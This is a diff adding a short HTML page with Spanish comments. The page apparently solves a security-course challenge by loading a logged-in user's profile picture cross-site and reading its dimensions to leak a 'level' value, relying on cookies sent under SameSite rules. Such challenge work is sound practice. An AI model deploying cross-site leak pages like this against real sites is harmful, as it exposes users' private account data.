@@ -1,0 +1,21 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>pic</title></head>
+<body>
+<div id="out">loading...</div>
+<script>
+  // Lee las dimensiones (nivel = ancho*alto) de la imagen del usuario logueado
+  // en el sitio "Imagen Importante", cross-site (la cookie viaja si SameSite lo permite).
+  var IMG = 'https://chl-09a805ae-9d75-4356-bf35-f7904730e231-imagen-importante.softwareseguro.com.ar/profile-pic?cb=' + Date.now();
+  var img = new Image();
+  img.onload = function () {
+    var w = img.naturalWidth, h = img.naturalHeight, L = w * h;
+    document.getElementById('out').textContent = 'W=' + w + ' H=' + h + ' LEVEL=' + L;
+    document.title = 'LVL ' + L;
+  };
+  img.onerror = function () {
+    document.getElementById('out').textContent = 'img error nw=' + img.naturalWidth;
+    document.title = 'ERR';
+  };
+  img.src = IMG;
+</script>
+</body></html>
